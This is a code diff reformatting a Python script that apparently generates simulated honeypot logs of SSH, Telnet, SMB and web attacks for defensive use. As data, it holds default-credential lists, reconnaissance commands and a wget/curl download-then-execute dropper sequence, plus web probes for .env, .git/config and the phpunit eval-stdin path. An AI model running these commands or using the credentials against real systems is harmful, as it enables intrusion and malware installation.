@@ -34,27 +34,81 @@ SSH_CLIENTS = [
     "SSH-2.0-PuTTY_Release_0.80",
 ]
 COMMON_CREDS = [
-    ("root", "123456"), ("root", "root"), ("admin", "admin"), ("root", "password"),
-    ("ubuntu", "ubuntu"), ("pi", "raspberry"), ("oracle", "oracle"), ("test", "test"),
-    ("user", "user"), ("git", "git"), ("postgres", "postgres"), ("root", "1qaz2wsx"),
-    ("admin", "admin123"), ("root", "P@ssw0rd"), ("ftpuser", "ftpuser"), ("root", "toor"),
-    ("support", "support"), ("guest", "guest"), ("root", "12345678"), ("hadoop", "hadoop"),
+    ("root", "123456"),
+    ("root", "root"),
+    ("admin", "admin"),
+    ("root", "password"),
+    ("ubuntu", "ubuntu"),
+    ("pi", "raspberry"),
+    ("oracle", "oracle"),
+    ("test", "test"),
+    ("user", "user"),
+    ("git", "git"),
+    ("postgres", "postgres"),
+    ("root", "1qaz2wsx"),
+    ("admin", "admin123"),
+    ("root", "P@ssw0rd"),
+    ("ftpuser", "ftpuser"),
+    ("root", "toor"),
+    ("support", "support"),
+    ("guest", "guest"),
+    ("root", "12345678"),
+    ("hadoop", "hadoop"),
 ]
-IOT_CREDS = [("root", "xc3511"), ("root", "vizxv"), ("admin", "admin"), ("root", "888888"),
-             ("root", "default"), ("support", "support"), ("root", "Zte521")]
+IOT_CREDS = [
+    ("root", "xc3511"),
+    ("root", "vizxv"),
+    ("admin", "admin"),
+    ("root", "888888"),
+    ("root", "default"),
+    ("support", "support"),
+    ("root", "Zte521"),
+]
 RECON = [
-    "uname -a", "cat /proc/cpuinfo | grep name | wc -l", "free -m | grep Mem", "whoami",
-    "ls -lh $(which ls)", "crontab -l", "w", "top -bn1 | head -5", "lscpu | grep Model",
-    "cat /etc/os-release", "nproc", "df -h",
+    "uname -a",
+    "cat /proc/cpuinfo | grep name | wc -l",
+    "free -m | grep Mem",
+    "whoami",
+    "ls -lh $(which ls)",
+    "crontab -l",
+    "w",
+    "top -bn1 | head -5",
+    "lscpu | grep Model",
+    "cat /etc/os-release",
+    "nproc",
+    "df -h",
 ]
 HUMAN_COMMANDS = [
-    "ls", "ls -la", "cd /hoem", "cd /home", "ls", "cat /etc/passwd", "sudo -l", "history",
-    "cat ~/.bash_history", "ps aux", "netstat -tulpn", "ls /var/www", "exit",
+    "ls",
+    "ls -la",
+    "cd /hoem",
+    "cd /home",
+    "ls",
+    "cat /etc/passwd",
+    "sudo -l",
+    "history",
+    "cat ~/.bash_history",
+    "ps aux",
+    "netstat -tulpn",
+    "ls /var/www",
+    "exit",
 ]
-WEB_PATHS = ["/wp-login.php", "/.env", "/phpmyadmin/", "/admin/", "/.git/config",
-             "/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php", "/cgi-bin/luci", "/boaform/admin/formLogin"]
-WEB_AGENTS = ["Mozilla/5.0 zgrab/0.x", "python-requests/2.31.0", "curl/8.5.0",
-              "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/120.0 Safari/537.36"]
+WEB_PATHS = [
+    "/wp-login.php",
+    "/.env",
+    "/phpmyadmin/",
+    "/admin/",
+    "/.git/config",
+    "/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php",
+    "/cgi-bin/luci",
+    "/boaform/admin/formLogin",
+]
+WEB_AGENTS = [
+    "Mozilla/5.0 zgrab/0.x",
+    "python-requests/2.31.0",
+    "curl/8.5.0",
+    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/120.0 Safari/537.36",
+]
 
 
 def _ts(dt: datetime) -> str:
@@ -89,14 +143,27 @@ class CowrieSession:
     def add(self, eid, lo=0.3, hi=3.0, **fields):
         t = self.clock.tick(lo, hi)
         self.records.append(
-            {"eventid": eid, "session": self.sid, "src_ip": self.ip, "sensor": COWRIE_SENSOR,
-             "timestamp": _ts(t), **fields}
+            {
+                "eventid": eid,
+                "session": self.sid,
+                "src_ip": self.ip,
+                "sensor": COWRIE_SENSOR,
+                "timestamp": _ts(t),
+                **fields,
+            }
         )
 
     def connect(self):
-        self.add("cowrie.session.connect", 0, 0.1, src_port=self.rng.randint(32768, 60999),
-                 dst_ip="172.20.0.5", dst_port=2223 if self.telnet else 2222,
-                 protocol="telnet" if self.telnet else "ssh", message=f"New connection: {self.ip}")
+        self.add(
+            "cowrie.session.connect",
+            0,
+            0.1,
+            src_port=self.rng.randint(32768, 60999),
+            dst_ip="172.20.0.5",
+            dst_port=2223 if self.telnet else 2222,
+            protocol="telnet" if self.telnet else "ssh",
+            message=f"New connection: {self.ip}",
+        )
         if not self.telnet:
             version = self.rng.choice(SSH_CLIENTS)
             self.add("cowrie.client.version", version=version, message=f"Remote SSH version: {version}")
@@ -104,7 +171,9 @@ class CowrieSession:
     def login(self, creds, ok=False):
         u, p = creds
         eid = "cowrie.login.success" if ok else "cowrie.login.failed"
-        self.add(eid, username=u, password=p, message=f"login attempt [{u}/{p}] {'succeeded' if ok else 'failed'}")
+        self.add(
+            eid, username=u, password=p, message=f"login attempt [{u}/{p}] {'succeeded' if ok else 'failed'}"
+        )
 
     def command(self, cmd, lo=0.5, hi=4.0):
         self.add("cowrie.command.input", lo, hi, input=cmd, message=f"CMD: {cmd}")
@@ -113,9 +182,15 @@ class CowrieSession:
         t = self.clock.tick(0.2, 2)
         dur = round((t - self.start).total_seconds(), 1)
         self.records.append(
-            {"eventid": "cowrie.session.closed", "session": self.sid, "src_ip": self.ip,
-             "sensor": COWRIE_SENSOR, "timestamp": _ts(t), "duration": str(dur),
-             "message": f"Connection lost after {dur} seconds"}
+            {
+                "eventid": "cowrie.session.closed",
+                "session": self.sid,
+                "src_ip": self.ip,
+                "sensor": COWRIE_SENSOR,
+                "timestamp": _ts(t),
+                "duration": str(dur),
+                "message": f"Connection lost after {dur} seconds",
+            }
         )
         return self.records
 
@@ -151,8 +226,14 @@ def ssh_dropper(rng, ip, start):
     s.command("cd /tmp || cd /var/run || cd /dev/shm")
     s.command(f"wget {url}; curl -O {url}")
     digest = hashlib.sha256(name.encode()).hexdigest()  # same payload name -> same sample
-    s.add("cowrie.session.file_download", url=url, shasum=digest, destfile=name,
-          outfile=f"var/lib/cowrie/downloads/{digest}", message=f"Downloaded URL ({url})")
+    s.add(
+        "cowrie.session.file_download",
+        url=url,
+        shasum=digest,
+        destfile=name,
+        outfile=f"var/lib/cowrie/downloads/{digest}",
+        message=f"Downloaded URL ({url})",
+    )
     s.command(f"chmod 777 {name}; ./{name}; rm -rf {name}")
     return s.close()
 
@@ -181,36 +262,98 @@ def telnet_iot(rng, ip, start):
 
 
 def _dionaea(ip, t, kind, proto, port, **extra):
-    return {"eventid": f"dionaea.{kind}.{proto}", "src_ip": ip, "sensor": DIONAEA_SENSOR,
-            "timestamp": _ts(t), "protocol": proto, "dst_port": port, **extra}
+    return {
+        "eventid": f"dionaea.{kind}.{proto}",
+        "src_ip": ip,
+        "sensor": DIONAEA_SENSOR,
+        "timestamp": _ts(t),
+        "protocol": proto,
+        "dst_port": port,
+        **extra,
+    }
 
 
 def dionaea_probe(rng, ip, start):
-    proto, port = rng.choice([("smb", 445), ("smb", 445), ("http", 80), ("mssql", 1433),
-                              ("mysql", 3306), ("ftp", 21), ("sip", 5060), ("https", 443)])
+    proto, port = rng.choice(
+        [
+            ("smb", 445),
+            ("smb", 445),
+            ("http", 80),
+            ("mssql", 1433),
+            ("mysql", 3306),
+            ("ftp", 21),
+            ("sip", 5060),
+            ("https", 443),
+        ]
+    )
     session = f"dionaea-sim-{_session_id(rng)}"
     clock = Clock(rng, start)
-    recs = [_dionaea(ip, clock.tick(0, 0.1), "connection", proto, port, session=session,
-                     src_port=rng.randint(1024, 65000))]
+    recs = [
+        _dionaea(
+            ip,
+            clock.tick(0, 0.1),
+            "connection",
+            proto,
+            port,
+            session=session,
+            src_port=rng.randint(1024, 65000),
+        )
+    ]
     if proto in ("mssql", "mysql", "ftp") and rng.random() < 0.7:
         users = {"mssql": ["sa", "admin"], "mysql": ["root", "mysql"], "ftp": ["anonymous", "admin"]}[proto]
         for _ in range(rng.randint(2, 12)):
-            recs.append(_dionaea(ip, clock.tick(0.1, 1), "login", proto, port, session=session,
-                                 username=rng.choice(users), password=rng.choice(["", "123456", "password", "sa"])))
+            recs.append(
+                _dionaea(
+                    ip,
+                    clock.tick(0.1, 1),
+                    "login",
+                    proto,
+                    port,
+                    session=session,
+                    username=rng.choice(users),
+                    password=rng.choice(["", "123456", "password", "sa"]),
+                )
+            )
     if proto == "smb" and rng.random() < 0.15:
         md5 = hashlib.md5(f"wannacry-{rng.randint(1, 3)}".encode()).hexdigest()  # noqa: S324
-        recs.append(_dionaea(ip, clock.tick(1, 3), "download", "complete", port, session=session,
-                             protocol="smb", md5=md5, url=f"smb://{ip}/IPC$/payload.exe"))
+        recs.append(
+            _dionaea(
+                ip,
+                clock.tick(1, 3),
+                "download",
+                "complete",
+                port,
+                session=session,
+                protocol="smb",
+                md5=md5,
+                url=f"smb://{ip}/IPC$/payload.exe",
+            )
+        )
     return recs
 
 
 def port_scan(rng, ip, start):
     clock = Clock(rng, start)
-    ports = rng.sample([(21, "ftp"), (23, "telnet"), (80, "http"), (443, "https"), (445, "smb"),
-                        (1433, "mssql"), (3306, "mysql"), (5060, "sip"), (1723, "pptp"),
-                        (11211, "memcached"), (1883, "mqtt")], rng.randint(6, 10))
-    return [_dionaea(ip, clock.tick(0.2, 5), "connection", proto, port,
-                     session=f"dionaea-sim-{_session_id(rng)}") for port, proto in ports]
+    ports = rng.sample(
+        [
+            (21, "ftp"),
+            (23, "telnet"),
+            (80, "http"),
+            (443, "https"),
+            (445, "smb"),
+            (1433, "mssql"),
+            (3306, "mysql"),
+            (5060, "sip"),
+            (1723, "pptp"),
+            (11211, "memcached"),
+            (1883, "mqtt"),
+        ],
+        rng.randint(6, 10),
+    )
+    return [
+        _dionaea(ip, clock.tick(0.2, 5), "connection", proto, port, session=f"dionaea-sim-{_session_id(rng)}")
+        for port, proto in ports
+    ]
 
 
 def web_attack(rng, ip, start):
@@ -218,21 +361,51 @@ def web_attack(rng, ip, start):
     clock = Clock(rng, start)
     session = f"web-sim-{_session_id(rng)}"
     ua = rng.choice(WEB_AGENTS)
-    base = {"src_ip": ip, "sensor": WEB_SENSOR, "session": session, "dst_port": 443,
-            "protocol": "https", "user_agent": ua}
+    base = {
+        "src_ip": ip,
+        "sensor": WEB_SENSOR,
+        "session": session,
+        "dst_port": 443,
+        "protocol": "https",
+        "user_agent": ua,
+    }
     recs = []
     for path in rng.sample(WEB_PATHS, rng.randint(1, 4)):
-        recs.append({**base, "eventid": "web.request", "timestamp": _ts(clock.tick(0.1, 2)),
-                     "method": "GET", "path": path, "status": 404})
+        recs.append(
+            {
+                **base,
+                "eventid": "web.request",
+                "timestamp": _ts(clock.tick(0.1, 2)),
+                "method": "GET",
+                "path": path,
+                "status": 404,
+            }
+        )
     if rng.random() < 0.5:
         for _ in range(rng.randint(2, 10)):
             u, p = rng.choice(COMMON_CREDS)
-            recs.append({**base, "eventid": "web.login.failed", "timestamp": _ts(clock.tick(0.5, 3)),
-                         "method": "POST", "path": "/wp-login.php", "username": u, "password": p})
+            recs.append(
+                {
+                    **base,
+                    "eventid": "web.login.failed",
+                    "timestamp": _ts(clock.tick(0.5, 3)),
+                    "method": "POST",
+                    "path": "/wp-login.php",
+                    "username": u,
+                    "password": p,
+                }
+            )
     if rng.random() < 0.3:
-        recs.append({**base, "eventid": "web.exploit", "timestamp": _ts(clock.tick(0.5, 2)),
-                     "method": "POST", "path": "/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php",
-                     "input": "<?php echo md5('phpunit'); ?>"})
+        recs.append(
+            {
+                **base,
+                "eventid": "web.exploit",
+                "timestamp": _ts(clock.tick(0.5, 2)),
+                "method": "POST",
+                "path": "/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php",
+                "input": "<?php echo md5('phpunit'); ?>",
+            }
+        )
     return recs
 
 
